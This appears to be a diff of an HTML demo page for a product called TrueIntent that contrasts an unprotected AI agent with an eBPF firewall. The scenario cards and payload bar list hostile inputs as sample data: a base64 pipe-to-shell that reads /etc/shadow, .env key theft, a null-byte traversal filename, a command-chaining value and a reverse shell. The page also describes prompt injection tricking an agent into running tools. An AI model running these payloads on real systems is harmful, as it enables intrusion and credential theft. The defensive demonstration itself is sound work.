@@ -1,542 +1,364 @@
 <!DOCTYPE html>
-<html lang="en" class="dark">
+<html lang="en">
 <head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>TrueIntent • Architecture Battle Arena</title>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="description" content="Compare unprotected AI agent tool execution side by side with TrueIntent kernel-level eBPF interception across five adversarial vectors.">
+  <title>TrueIntent: Architecture Battle Arena</title>
 
-  <!-- Typography: Plus Jakarta Sans & JetBrains Mono -->
-  <link rel="preconnect" href="https://fonts.googleapis.com">
-  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="./styles.css">
 
-  <!-- Tailwind CSS via CDN -->
-  <script src="https://cdn.tailwindcss.com"></script>
-  <script>
-    tailwind.config = {
-      darkMode: 'class',
-      theme: {
-        extend: {
-          fontFamily: {
-            sans: ['"Plus Jakarta Sans"', '-apple-system', 'BlinkMacSystemFont', 'sans-serif'],
-            mono: ['"JetBrains Mono"', 'Menlo', 'monospace'],
-          },
-          colors: {
-            app: {
-              bg: '#09090b',
-              surface: '#111114',
-              elevated: '#18181b',
-              border: '#27272a',
-              'border-subtle': '#1f1f23',
-              muted: '#71717a',
-              text: '#f4f4f5'
-            }
-          }
-        }
-      }
-    }
-  </script>
-
-  <!-- Lucide Icons & GSAP -->
   <script src="https://unpkg.com/lucide@latest"></script>
   <script src="https://cdnjs.cloudflare.com/ajax/libs/gsap/3.12.5/gsap.min.js"></script>
-
-  <style>
-    body {
-      background-color: #09090b;
-      color: #f4f4f5;
-      font-family: 'Plus Jakarta Sans', -apple-system, BlinkMacSystemFont, sans-serif;
-      -webkit-font-smoothing: antialiased;
-    }
-
-    .bg-grid {
-      background-size: 32px 32px;
-      background-image: 
-        linear-gradient(to right, rgba(255, 255, 255, 0.02) 1px, transparent 1px),
-        linear-gradient(to bottom, rgba(255, 255, 255, 0.02) 1px, transparent 1px);
-    }
-
-    .surface-card {
-      background-color: #111114;
-      border: 1px solid #222226;
-      border-radius: 14px;
-      transition: border-color 0.15s ease;
-    }
-    .surface-card:hover {
-      border-color: #2f2f35;
-    }
-
-    pre, code {
-      font-family: 'JetBrains Mono', monospace;
-    }
-
-    ::-webkit-scrollbar {
-      width: 5px;
-      height: 5px;
-    }
-    ::-webkit-scrollbar-track {
-      background: #09090b;
-    }
-    ::-webkit-scrollbar-thumb {
-      background: #27272a;
-      border-radius: 4px;
-    }
-  </style>
 </head>
+<body>
+  <a class="skip" href="#main">Skip to content</a>
 
-<body class="min-h-screen bg-app-bg bg-grid antialiased selection:bg-emerald-500/20 selection:text-emerald-400 pb-20">
-
-  <!-- ===================================================================== -->
-  <!-- 1. NAVIGATION BAR                                                     -->
-  <!-- ===================================================================== -->
-  <header class="sticky top-0 z-50 bg-[#09090b]/85 backdrop-blur-md border-b border-app-border-subtle px-4 sm:px-8 py-3">
-    <div class="max-w-7xl mx-auto flex items-center justify-between">
-      
-      <!-- Brand & Title -->
-      <div class="flex items-center space-x-3">
-        <a href="/" class="flex items-center space-x-2.5 group">
-          <div class="w-8 h-8 rounded-lg bg-zinc-800/80 border border-zinc-700/60 flex items-center justify-center text-zinc-100 group-hover:text-emerald-400 group-hover:border-emerald-500/40 transition-colors">
-            <i data-lucide="shield" class="w-4 h-4"></i>
-          </div>
-          <div class="flex items-center space-x-2">
-            <span class="font-bold text-sm tracking-tight text-zinc-100">True<span class="text-emerald-400">Intent</span></span>
-            <span class="text-[10px] font-mono px-1.5 py-0.5 rounded bg-zinc-800 text-zinc-400 border border-zinc-700/50">ARENA</span>
-          </div>
+  <header class="site-header">
+    <div class="container header-inner">
+      <div class="brand-group">
+        <a href="/" class="brand-link" aria-label="TrueIntent home">
+          <span class="brand-mark" aria-hidden="true">
+            <i data-lucide="shield" class="icon-sm"></i>
+          </span>
+          <span class="brand-name">TrueIntent</span>
+          <span class="brand-tag">Battle arena</span>
         </a>
 
-        <div class="hidden md:flex items-center space-x-2 pl-4 border-l border-zinc-800 text-[11px] font-mono text-zinc-400">
-          <span class="inline-flex items-center space-x-1.5 px-2 py-0.5 rounded bg-zinc-900 border border-zinc-800">
-            <span class="w-1.5 h-1.5 rounded-full bg-emerald-400"></span>
-            <span>Kernel eBPF vs Zero-Defense AI</span>
+        <div class="header-telemetry">
+          <span class="port-status">
+            <span>Kernel eBPF vs zero-defense AI</span>
           </span>
         </div>
       </div>
 
-      <!-- Live Visualizer Link -->
-      <div class="flex items-center space-x-3">
-        <a href="/" class="flex items-center space-x-1.5 px-3 py-1.5 rounded-lg text-xs font-mono bg-zinc-900 border border-zinc-800 text-zinc-200 hover:border-zinc-700 hover:text-white transition-colors">
-          <i data-lucide="arrow-left" class="w-3.5 h-3.5 text-zinc-400"></i>
-          <span>Live Visualizer</span>
+      <nav class="header-actions" aria-label="Arena navigation">
+        <a href="/" class="btn btn--line btn--sm">
+          <i data-lucide="arrow-left" class="icon-sm" aria-hidden="true"></i>
+          <span>Live visualizer</span>
         </a>
-      </div>
+      </nav>
     </div>
   </header>
 
-  <!-- ===================================================================== -->
-  <!-- 2. HERO HEADLINE & SCENARIO SELECTOR                                  -->
-  <!-- ===================================================================== -->
-  <main class="max-w-7xl mx-auto px-4 sm:px-8 py-8 space-y-7">
-    
-    <!-- Title Section -->
-    <div class="text-center max-w-2xl mx-auto space-y-2">
-      <div class="inline-flex items-center space-x-2 text-xs font-mono text-emerald-400">
-        <span class="w-1.5 h-1.5 rounded-full bg-emerald-400"></span>
-        <span>Dual Architecture Exploit Arena</span>
-      </div>
-      <h1 class="text-3xl sm:text-4xl font-extrabold text-zinc-100 tracking-tight">
-        Architectural Impact Comparison
-      </h1>
-      <p class="text-xs sm:text-sm text-zinc-400">
-        Choose an attack vector below to observe how unprotected LLM execution compares to kernel-level eBPF interception.
-      </p>
-    </div>
-
-    <!-- 5 Clean Scenario Cards -->
-    <div class="surface-card p-5 space-y-4">
-      <div class="flex items-center justify-between text-xs border-b border-zinc-800 pb-3 font-mono">
-        <span class="flex items-center space-x-2 font-medium text-zinc-300 uppercase tracking-wider text-[11px]">
-          <i data-lucide="crosshair" class="w-3.5 h-3.5 text-emerald-400"></i>
-          <span>1. Select Real-World Adversarial Directive</span>
-        </span>
-        <span class="text-zinc-500 font-mono text-[11px] hidden sm:inline">Click any vector to stage</span>
+  <main id="main" class="container page-main">
+    <section class="arena-intro" aria-labelledby="arena-title">
+      <div class="arena-copy">
+        <h1 id="arena-title">Architectural impact comparison.</h1>
+        <p class="arena-lede">
+          Select an adversarial vector to compare unprotected LLM execution directly against kernel-level eBPF interception on the same payload.
+        </p>
       </div>
 
-      <div class="grid grid-cols-2 sm:grid-cols-3 lg:grid-cols-5 gap-2.5" id="scenario-selector-grid">
-        
-        <!-- Scenario 1: Base64 /etc/shadow -->
-        <button onclick="selectScenario('base64')" id="btn-card-base64" class="scen-card p-3 rounded-xl bg-zinc-800/90 border border-emerald-500/50 text-left transition-colors cursor-pointer group relative">
-          <div class="flex items-center justify-between mb-1.5">
-            <span class="text-[10px] font-mono px-1.5 py-0.5 rounded bg-rose-500/10 text-rose-400 font-medium border border-rose-500/20">HIGH</span>
-            <span class="text-[9px] font-mono text-zinc-500">AML.T0043</span>
-          </div>
-          <div class="text-xs font-semibold text-zinc-100">Base64 Shell Pipe</div>
-          <div class="text-[11px] text-zinc-400 font-mono mt-0.5">cat /etc/shadow</div>
-        </button>
+      <div class="color-legend" aria-label="Semantic color key">
+        <span class="legend-item"><span class="legend-swatch legend-swatch--safe" aria-hidden="true"></span>Allow / safe</span>
+        <span class="legend-item"><span class="legend-swatch legend-swatch--warn" aria-hidden="true"></span>Inspect / evasion</span>
+        <span class="legend-item"><span class="legend-swatch legend-swatch--error" aria-hidden="true"></span>Block / breach</span>
+      </div>
+    </section>
 
-        <!-- Scenario 2: Secret .env API Key -->
-        <button onclick="selectScenario('env')" id="btn-card-env" class="scen-card p-3 rounded-xl bg-zinc-900/60 border border-zinc-800 text-left transition-colors cursor-pointer group hover:border-zinc-700 relative">
-          <div class="flex items-center justify-between mb-1.5">
-            <span class="text-[10px] font-mono px-1.5 py-0.5 rounded bg-rose-500/10 text-rose-400 font-medium border border-rose-500/20">CRITICAL</span>
-            <span class="text-[9px] font-mono text-zinc-500">AML.T0024</span>
-          </div>
-          <div class="text-xs font-semibold text-zinc-200">API Key Exfil</div>
-          <div class="text-[11px] text-zinc-500 font-mono mt-0.5">read_file env/.env</div>
-        </button>
-
-        <!-- Scenario 3: Null Byte %00 Traversal -->
-        <button onclick="selectScenario('nullbyte')" id="btn-card-nullbyte" class="scen-card p-3 rounded-xl bg-zinc-900/60 border border-zinc-800 text-left transition-colors cursor-pointer group hover:border-zinc-700 relative">
-          <div class="flex items-center justify-between mb-1.5">
-            <span class="text-[10px] font-mono px-1.5 py-0.5 rounded bg-amber-500/10 text-amber-400 font-medium border border-amber-500/20">EVASION</span>
-            <span class="text-[9px] font-mono text-zinc-500">AML.T0043</span>
-          </div>
-          <div class="text-xs font-semibold text-zinc-200">Null Byte Traversal</div>
-          <div class="text-[11px] text-zinc-500 font-mono mt-0.5">passwd%00.png</div>
-        </button>
-
-        <!-- Scenario 4: Command Chaining Delimiters -->
-        <button onclick="selectScenario('chaining')" id="btn-card-chaining" class="scen-card p-3 rounded-xl bg-zinc-900/60 border border-zinc-800 text-left transition-colors cursor-pointer group hover:border-zinc-700 relative">
-          <div class="flex items-center justify-between mb-1.5">
-            <span class="text-[10px] font-mono px-1.5 py-0.5 rounded bg-rose-500/10 text-rose-400 font-medium border border-rose-500/20">EXEC</span>
-            <span class="text-[9px] font-mono text-zinc-500">AML.T0016</span>
-          </div>
-          <div class="text-xs font-semibold text-zinc-200">Command Chaining</div>
-          <div class="text-[11px] text-zinc-500 font-mono mt-0.5">/index.html|id|</div>
-        </button>
-
-        <!-- Scenario 5: Reverse TCP Shell -->
-        <button onclick="selectScenario('reverse')" id="btn-card-reverse" class="scen-card p-3 rounded-xl bg-zinc-900/60 border border-zinc-800 text-left transition-colors cursor-pointer group hover:border-zinc-700 relative col-span-2 sm:col-span-1">
-          <div class="flex items-center justify-between mb-1.5">
-            <span class="text-[10px] font-mono px-1.5 py-0.5 rounded bg-rose-500/10 text-rose-400 font-medium border border-rose-500/20">C2 VECTOR</span>
-            <span class="text-[9px] font-mono text-zinc-500">AML.T0040</span>
-          </div>
-          <div class="text-xs font-semibold text-zinc-200">Reverse TCP Shell</div>
-          <div class="text-[11px] text-zinc-500 font-mono mt-0.5">socket connect()</div>
-        </button>
-
+    <section class="scenario-section" aria-labelledby="arena-vectors-title">
+      <div class="section-head">
+        <h2 id="arena-vectors-title">Select adversarial directive</h2>
+        <span class="section-note">Click any vector to stage the run</span>
       </div>
 
-      <!-- Action Prompt Banner & Trigger Button -->
-      <div class="flex flex-col sm:flex-row items-stretch sm:items-center space-y-2 sm:space-y-0 sm:space-x-3 pt-1">
-        <div class="flex-1 px-3.5 py-2.5 rounded-lg bg-[#0a0a0d] border border-zinc-800 font-mono text-xs flex items-center space-x-2.5 overflow-hidden">
-          <div class="flex items-center space-x-1.5 text-zinc-500 flex-shrink-0">
-            <i data-lucide="code" class="w-3.5 h-3.5 text-zinc-400"></i>
-            <span class="font-medium text-[11px] text-zinc-400 uppercase">Input Payload:</span>
-          </div>
-          <span id="active-payload-text" class="text-zinc-200 font-mono truncate">
-            echo Y2F0IC9ldGMvc2hhZG93 | base64 -d | sh
+      <div class="scenario-rail" id="scenario-selector-grid">
+        <button type="button" onclick="selectScenario('base64')" id="btn-card-base64" class="scen-card scenario-item is-selected">
+          <span class="scenario-meta">
+            <span class="sev-text sev-text--error">High</span>
+            <span class="atlas-id">AML.T0043</span>
           </span>
-        </div>
+          <span class="scenario-name">Base64 shell pipe</span>
+          <span class="scenario-code">cat /etc/shadow</span>
+        </button>
 
-        <button onclick="triggerVisualSimulation()" id="btn-simulate" class="px-5 py-2.5 rounded-lg text-xs font-semibold bg-emerald-500 hover:bg-emerald-400 text-zinc-950 transition-colors flex items-center justify-center space-x-2 cursor-pointer active:scale-95">
-          <i data-lucide="play" class="w-3.5 h-3.5 fill-current"></i>
-          <span>Simulate Attack</span>
+        <button type="button" onclick="selectScenario('env')" id="btn-card-env" class="scen-card scenario-item">
+          <span class="scenario-meta">
+            <span class="sev-text sev-text--error">Critical</span>
+            <span class="atlas-id">AML.T0024</span>
+          </span>
+          <span class="scenario-name">API key exfil</span>
+          <span class="scenario-code">read_file env/.env</span>
+        </button>
+
+        <button type="button" onclick="selectScenario('nullbyte')" id="btn-card-nullbyte" class="scen-card scenario-item">
+          <span class="scenario-meta">
+            <span class="sev-text sev-text--warn">Evasion</span>
+            <span class="atlas-id">AML.T0043</span>
+          </span>
+          <span class="scenario-name">Null byte traversal</span>
+          <span class="scenario-code">passwd%00.png</span>
+        </button>
+
+        <button type="button" onclick="selectScenario('chaining')" id="btn-card-chaining" class="scen-card scenario-item">
+          <span class="scenario-meta">
+            <span class="sev-text sev-text--error">Execution</span>
+            <span class="atlas-id">AML.T0016</span>
+          </span>
+          <span class="scenario-name">Command chaining</span>
+          <span class="scenario-code">/index.html|id|</span>
+        </button>
+
+        <button type="button" onclick="selectScenario('reverse')" id="btn-card-reverse" class="scen-card scenario-item">
+          <span class="scenario-meta">
+            <span class="sev-text sev-text--error">C2 vector</span>
+            <span class="atlas-id">AML.T0040</span>
+          </span>
+          <span class="scenario-name">Reverse TCP shell</span>
+          <span class="scenario-code">socket connect()</span>
         </button>
       </div>
-    </div>
 
-    <!-- ===================================================================== -->
-    <!-- 3. SIDE-BY-SIDE ARCHITECTURAL ARENA                                   -->
-    <!-- ===================================================================== -->
-    <div class="grid grid-cols-1 lg:grid-cols-2 gap-6">
+      <div class="payload-bar">
+        <div class="payload-display">
+          <i data-lucide="code" class="icon-sm" aria-hidden="true"></i>
+          <span class="payload-label">Input payload</span>
+          <code id="active-payload-text" class="payload-code">echo Y2F0IC9ldGMvc2hhZG93 | base64 -d | sh</code>
+        </div>
 
-      <!-- LEFT: UNPROTECTED AGENT (ZERO DEFENSE) -->
-      <div class="surface-card p-5 space-y-5 border-rose-900/30 bg-[#100d0e] flex flex-col justify-between">
-        
-        <div class="space-y-3">
-          <div class="flex items-center justify-between border-b border-rose-900/40 pb-3">
-            <div class="flex items-center space-x-2">
-              <span class="w-2 h-2 rounded-full bg-rose-500"></span>
-              <span class="text-xs font-mono font-medium text-rose-400 uppercase tracking-wider">Unprotected System</span>
-            </div>
-            <span class="px-2 py-0.5 rounded text-[10px] font-mono font-medium bg-rose-500/10 text-rose-400 border border-rose-500/20">
-              ZERO eBPF DEFENSE
+        <button type="button" onclick="triggerVisualSimulation()" id="btn-simulate" class="btn">
+          <i data-lucide="play" class="icon-sm" aria-hidden="true"></i>
+          <span>Simulate attack</span>
+        </button>
+      </div>
+    </section>
+
+    <section class="arena-grid" aria-label="Side-by-side defense comparison">
+      <!-- Unprotected System -->
+      <article class="arena-col arena-col--unprot ticks">
+        <div class="arena-col-head">
+          <h2>Standard AI agent setup</h2>
+          <div class="arena-col-meta">
+            <span class="arena-col-label arena-col-label--error">Unprotected system</span>
+            <span class="atlas-id">Zero eBPF defense</span>
+          </div>
+          <p class="arena-col-sub">Tool execution is dispatched directly to the host OS with zero kernel verification.</p>
+        </div>
+
+        <div class="trajectory-wrap">
+          <div class="trajectory-head">
+            <span>Execution trajectory</span>
+            <span id="badge-unprot-flow" class="step-state--error">Ready</span>
+          </div>
+
+          <ol class="trajectory-list">
+            <li id="unprot-node-1" class="trajectory-step">
+              <i data-lucide="skull" class="icon-sm step-icon step-icon--error" aria-hidden="true"></i>
+              <div class="step-body">
+                <div class="step-top">
+                  <span class="step-title">1. Evasive prompt injected</span>
+                  <span class="step-state step-state--error">Obfuscated</span>
+                </div>
+                <span class="step-desc" id="unprot-text-1">Encoded payload sent to LLM</span>
+              </div>
+            </li>
+
+            <li id="unprot-node-2" class="trajectory-step">
+              <i data-lucide="bot" class="icon-sm step-icon step-icon--warn" aria-hidden="true"></i>
+              <div class="step-body">
+                <div class="step-top">
+                  <span class="step-title">2. AI agent executes tool</span>
+                  <span class="step-state step-state--warn">Bypassed</span>
+                </div>
+                <span class="step-desc">Model alignment tricked by disguise</span>
+              </div>
+            </li>
+
+            <li id="unprot-node-3" class="trajectory-step">
+              <i data-lucide="unlock" class="icon-sm step-icon step-icon--error" aria-hidden="true"></i>
+              <div class="step-body">
+                <div class="step-top">
+                  <span class="step-title step-title--error">3. Host OS compromise</span>
+                  <span class="step-state step-state--error">Breached</span>
+                </div>
+                <span class="step-desc" id="unprot-text-3">Root subprocess executed and data leaked</span>
+              </div>
+            </li>
+          </ol>
+        </div>
+
+        <div class="arena-score-row">
+          <div class="arena-score">
+            <span class="arena-score-label">System integrity</span>
+            <span id="metric-unprot-breach" class="arena-score-val arena-score-val--error">
+              <i data-lucide="alert-triangle" class="icon-sm" aria-hidden="true"></i>
+              <span>Compromised</span>
             </span>
+            <span class="arena-score-sub">Root permissions stolen</span>
           </div>
 
-          <div>
-            <h2 class="text-lg font-bold text-zinc-100 flex items-center space-x-2">
-              <span>Standard AI Agent Setup</span>
-            </h2>
-            <p class="text-xs text-zinc-400 mt-0.5">Tool execution is directly dispatched to the host OS with zero kernel verification.</p>
-          </div>
-        </div>
-
-        <!-- Visual Flow Diagram -->
-        <div class="space-y-2">
-          <div class="text-[11px] font-mono text-zinc-400 font-medium uppercase tracking-wider flex items-center justify-between">
-            <span>Execution Trajectory</span>
-            <span id="badge-unprot-flow" class="text-rose-400 font-medium font-mono text-[11px]">READY</span>
-          </div>
-
-          <div class="p-3.5 rounded-xl bg-[#0a0a0d] border border-zinc-800 space-y-2.5 font-mono">
-            
-            <div id="unprot-node-1" class="flex items-center space-x-3 p-2.5 rounded-lg bg-zinc-900/60 border border-zinc-800 transition-all">
-              <div class="w-8 h-8 rounded-lg bg-rose-500/10 border border-rose-500/20 flex items-center justify-center flex-shrink-0 text-rose-400">
-                <i data-lucide="skull" class="w-3.5 h-3.5"></i>
-              </div>
-              <div class="flex-1 min-w-0">
-                <div class="flex items-center justify-between">
-                  <span class="text-xs font-semibold text-zinc-200">1. Evasive Prompt Injected</span>
-                  <span class="text-[10px] font-mono text-rose-400">OBFUSCATED</span>
-                </div>
-                <div class="text-[11px] text-zinc-400 truncate" id="unprot-text-1">Encoded payload sent to LLM</div>
-              </div>
-            </div>
-
-            <div class="flex justify-center -my-1 text-rose-400/40">
-              <i data-lucide="arrow-down" class="w-3.5 h-3.5"></i>
-            </div>
-
-            <div id="unprot-node-2" class="flex items-center space-x-3 p-2.5 rounded-lg bg-zinc-900/60 border border-zinc-800 transition-all">
-              <div class="w-8 h-8 rounded-lg bg-amber-500/10 border border-amber-500/20 flex items-center justify-center flex-shrink-0 text-amber-400">
-                <i data-lucide="bot" class="w-3.5 h-3.5"></i>
-              </div>
-              <div class="flex-1 min-w-0">
-                <div class="flex items-center justify-between">
-                  <span class="text-xs font-semibold text-zinc-200">2. AI Agent Executes Tool</span>
-                  <span class="text-[10px] font-mono text-amber-400">BYPASSED</span>
-                </div>
-                <div class="text-[11px] text-zinc-400 truncate">Model alignment tricked by disguise</div>
-              </div>
-            </div>
-
-            <div class="flex justify-center -my-1 text-rose-400/40">
-              <i data-lucide="arrow-down" class="w-3.5 h-3.5"></i>
-            </div>
-
-            <div id="unprot-node-3" class="flex items-center space-x-3 p-2.5 rounded-lg bg-rose-500/10 border border-rose-500/20 transition-all">
-              <div class="w-8 h-8 rounded-lg bg-rose-500/20 border border-rose-500/30 flex items-center justify-center flex-shrink-0 text-rose-400">
-                <i data-lucide="unlock" class="w-3.5 h-3.5"></i>
-              </div>
-              <div class="flex-1 min-w-0">
-                <div class="flex items-center justify-between">
-                  <span class="text-xs font-semibold text-rose-400">3. Host OS Compromise</span>
-                  <span class="text-[10px] font-mono text-rose-400 font-bold">BREACHED</span>
-                </div>
-                <div class="text-[11px] text-zinc-300 truncate" id="unprot-text-3">Root subprocess executed & data leaked</div>
-              </div>
-            </div>
-
-          </div>
-        </div>
-
-        <!-- Scorecards -->
-        <div class="grid grid-cols-2 gap-2.5 pt-1">
-          <div class="p-3 rounded-lg bg-[#0a0a0d] border border-zinc-800 text-center space-y-0.5">
-            <div class="text-[10px] font-mono text-zinc-500 uppercase">System Integrity</div>
-            <div id="metric-unprot-breach" class="text-sm font-bold text-rose-400 flex items-center justify-center space-x-1 font-mono">
-              <i data-lucide="alert-triangle" class="w-3.5 h-3.5"></i>
-              <span>COMPROMISED</span>
-            </div>
-            <div class="text-[10px] font-mono text-zinc-500">Root permissions stolen</div>
-          </div>
-
-          <div class="p-3 rounded-lg bg-[#0a0a0d] border border-zinc-800 text-center space-y-0.5">
-            <div class="text-[10px] font-mono text-zinc-500 uppercase">Data Privacy</div>
-            <div id="metric-unprot-leak" class="text-sm font-bold text-rose-400 flex items-center justify-center space-x-1 font-mono">
-              <i data-lucide="radio" class="w-3.5 h-3.5"></i>
-              <span>LEAKED</span>
-            </div>
-            <div class="text-[10px] font-mono text-zinc-500">Exfiltrated to attacker</div>
-          </div>
-        </div>
-
-        <!-- Result Stamp -->
-        <div id="stamp-unprotected" class="p-3 rounded-lg bg-rose-500/10 border border-rose-500/30 text-center font-mono font-bold text-xs text-rose-400 flex items-center justify-center space-x-2">
-          <i data-lucide="x-circle" class="w-4 h-4"></i>
-          <span id="stamp-unprotected-text">RESULT: UNCHECKED MALICIOUS EXECUTION</span>
-        </div>
-
-      </div>
-
-      <!-- RIGHT: TRUEINTENT eBPF DEFENSE -->
-      <div class="surface-card p-5 space-y-5 border-emerald-900/30 bg-[#0d1210] flex flex-col justify-between">
-        
-        <div class="space-y-3">
-          <div class="flex items-center justify-between border-b border-emerald-900/40 pb-3">
-            <div class="flex items-center space-x-2">
-              <span class="w-2 h-2 rounded-full bg-emerald-400"></span>
-              <span class="text-xs font-mono font-medium text-emerald-400 uppercase tracking-wider">Active Kernel Defense</span>
-            </div>
-            <span class="px-2 py-0.5 rounded text-[10px] font-mono font-medium bg-emerald-500/10 text-emerald-400 border border-emerald-500/20">
-              eBPF UPROBE PROTECTED
+          <div class="arena-score">
+            <span class="arena-score-label">Data privacy</span>
+            <span id="metric-unprot-leak" class="arena-score-val arena-score-val--error">
+              <i data-lucide="radio" class="icon-sm" aria-hidden="true"></i>
+              <span>Leaked</span>
             </span>
-          </div>
-
-          <div>
-            <h2 class="text-lg font-bold text-zinc-100 flex items-center space-x-2">
-              <span>TrueIntent eBPF Firewall</span>
-            </h2>
-            <p class="text-xs text-zinc-400 mt-0.5">Inspects encrypted memory buffers via kernel uprobe and terminates dangerous packets.</p>
+            <span class="arena-score-sub">Exfiltrated to attacker</span>
           </div>
         </div>
 
-        <!-- Visual Flow Diagram -->
-        <div class="space-y-2">
-          <div class="text-[11px] font-mono text-zinc-400 font-medium uppercase tracking-wider flex items-center justify-between">
-            <span>Kernel Interception Trajectory</span>
-            <span id="badge-prot-flow" class="text-emerald-400 font-medium font-mono text-[11px]">ACTIVE</span>
+        <div id="stamp-unprotected" class="arena-stamp arena-stamp--error" role="status">
+          <i data-lucide="x-circle" class="icon-sm" aria-hidden="true"></i>
+          <span id="stamp-unprotected-text">Result: unchecked malicious execution</span>
+        </div>
+      </article>
+
+      <!-- TrueIntent Protected System -->
+      <article class="arena-col arena-col--prot ticks">
+        <div class="arena-col-head">
+          <h2>TrueIntent eBPF firewall</h2>
+          <div class="arena-col-meta">
+            <span class="arena-col-label arena-col-label--accent">Active kernel defense</span>
+            <span class="atlas-id">eBPF uprobe protected</span>
+          </div>
+          <p class="arena-col-sub">Inspects encrypted memory buffers via kernel uprobe and terminates dangerous packets.</p>
+        </div>
+
+        <div class="trajectory-wrap">
+          <div class="trajectory-head">
+            <span>Kernel interception trajectory</span>
+            <span id="badge-prot-flow" class="step-state--accent">Active</span>
           </div>
 
-          <div class="p-3.5 rounded-xl bg-[#0a0a0d] border border-zinc-800 space-y-2.5 font-mono">
-            
-            <div id="prot-node-1" class="flex items-center space-x-3 p-2.5 rounded-lg bg-zinc-900/60 border border-zinc-800 transition-all">
-              <div class="w-8 h-8 rounded-lg bg-cyan-500/10 border border-cyan-500/20 flex items-center justify-center flex-shrink-0 text-cyan-400">
-                <i data-lucide="cpu" class="w-3.5 h-3.5"></i>
-              </div>
-              <div class="flex-1 min-w-0">
-                <div class="flex items-center justify-between">
-                  <span class="text-xs font-semibold text-zinc-200">1. eBPF Kernel Memory Tap</span>
-                  <span class="text-[10px] font-mono text-cyan-400 font-medium">&lt;0.8ms ZERO-COPY</span>
+          <ol class="trajectory-list">
+            <li id="prot-node-1" class="trajectory-step">
+              <i data-lucide="cpu" class="icon-sm step-icon step-icon--warn" aria-hidden="true"></i>
+              <div class="step-body">
+                <div class="step-top">
+                  <span class="step-title">1. eBPF kernel memory tap</span>
+                  <span class="step-state step-state--warn">&lt;0.8ms zero-copy</span>
                 </div>
-                <div class="text-[11px] text-zinc-400 truncate">libssl.so:SSL_write tap captured buffer</div>
+                <span class="step-desc">libssl.so:SSL_write tap captured buffer</span>
               </div>
-            </div>
+            </li>
 
-            <div class="flex justify-center -my-1 text-emerald-400/40">
-              <i data-lucide="arrow-down" class="w-3.5 h-3.5"></i>
-            </div>
-
-            <div id="prot-node-2" class="flex items-center space-x-3 p-2.5 rounded-lg bg-zinc-900/60 border border-zinc-800 transition-all">
-              <div class="w-8 h-8 rounded-lg bg-amber-500/10 border border-amber-500/20 flex items-center justify-center flex-shrink-0 text-amber-400">
-                <i data-lucide="shield-alert" class="w-3.5 h-3.5"></i>
-              </div>
-              <div class="flex-1 min-w-0">
-                <div class="flex items-center justify-between">
-                  <span class="text-xs font-semibold text-zinc-200">2. Unmasked & Analyzed</span>
-                  <span class="text-[10px] font-mono text-amber-400 font-medium">FLAGGED MALICIOUS</span>
+            <li id="prot-node-2" class="trajectory-step">
+              <i data-lucide="shield-alert" class="icon-sm step-icon step-icon--warn" aria-hidden="true"></i>
+              <div class="step-body">
+                <div class="step-top">
+                  <span class="step-title">2. Unmasked and analyzed</span>
+                  <span class="step-state step-state--warn">Flagged malicious</span>
                 </div>
-                <div class="text-[11px] text-zinc-400 truncate" id="prot-text-2">Hidden intent decoded instantly</div>
+                <span class="step-desc" id="prot-text-2">Hidden intent decoded instantly</span>
               </div>
-            </div>
+            </li>
 
-            <div class="flex justify-center -my-1 text-emerald-400/40">
-              <i data-lucide="arrow-down" class="w-3.5 h-3.5"></i>
-            </div>
-
-            <div id="prot-node-3" class="flex items-center space-x-3 p-2.5 rounded-lg bg-emerald-500/10 border border-emerald-500/20 transition-all">
-              <div class="w-8 h-8 rounded-lg bg-emerald-500/20 border border-emerald-500/30 flex items-center justify-center flex-shrink-0 text-emerald-400">
-                <i data-lucide="shield-check" class="w-3.5 h-3.5"></i>
-              </div>
-              <div class="flex-1 min-w-0">
-                <div class="flex items-center justify-between">
-                  <span class="text-xs font-semibold text-emerald-400">3. Wire Drop (HTTP 403)</span>
-                  <span class="text-[10px] font-mono text-emerald-400 font-bold">NEUTRALIZED</span>
+            <li id="prot-node-3" class="trajectory-step">
+              <i data-lucide="shield-check" class="icon-sm step-icon step-icon--accent" aria-hidden="true"></i>
+              <div class="step-body">
+                <div class="step-top">
+                  <span class="step-title step-title--accent">3. Wire drop (HTTP 403)</span>
+                  <span class="step-state step-state--accent">Neutralized</span>
                 </div>
-                <div class="text-[11px] text-zinc-300 truncate">Socket dropped before host execution</div>
+                <span class="step-desc">Socket dropped before host execution</span>
               </div>
-            </div>
+            </li>
+          </ol>
+        </div>
 
+        <div class="arena-score-row">
+          <div class="arena-score">
+            <span class="arena-score-label">System integrity</span>
+            <span id="metric-prot-breach" class="arena-score-val arena-score-val--accent">
+              <i data-lucide="lock" class="icon-sm" aria-hidden="true"></i>
+              <span>Protected</span>
+            </span>
+            <span class="arena-score-sub">Host boundary enforced</span>
+          </div>
+
+          <div class="arena-score">
+            <span class="arena-score-label">Data privacy</span>
+            <span id="metric-prot-leak" class="arena-score-val arena-score-val--accent">
+              <i data-lucide="shield-check" class="icon-sm" aria-hidden="true"></i>
+              <span>Safe</span>
+            </span>
+            <span class="arena-score-sub">Zero data accessed or read</span>
           </div>
         </div>
 
-        <!-- Scorecards -->
-        <div class="grid grid-cols-2 gap-2.5 pt-1">
-          <div class="p-3 rounded-lg bg-[#0a0a0d] border border-zinc-800 text-center space-y-0.5">
-            <div class="text-[10px] font-mono text-zinc-500 uppercase">System Integrity</div>
-            <div id="metric-prot-breach" class="text-sm font-bold text-emerald-400 flex items-center justify-center space-x-1 font-mono">
-              <i data-lucide="lock" class="w-3.5 h-3.5"></i>
-              <span>PROTECTED</span>
-            </div>
-            <div class="text-[10px] font-mono text-zinc-500">Host 100% impenetrable</div>
-          </div>
-
-          <div class="p-3 rounded-lg bg-[#0a0a0d] border border-zinc-800 text-center space-y-0.5">
-            <div class="text-[10px] font-mono text-zinc-500 uppercase">Data Privacy</div>
-            <div id="metric-prot-leak" class="text-sm font-bold text-emerald-400 flex items-center justify-center space-x-1 font-mono">
-              <i data-lucide="shield-check" class="w-3.5 h-3.5"></i>
-              <span>SAFE</span>
-            </div>
-            <div class="text-[10px] font-mono text-zinc-500">Zero data accessed or read</div>
-          </div>
+        <div id="stamp-protected" class="arena-stamp arena-stamp--accent" role="status">
+          <i data-lucide="check-circle-2" class="icon-sm" aria-hidden="true"></i>
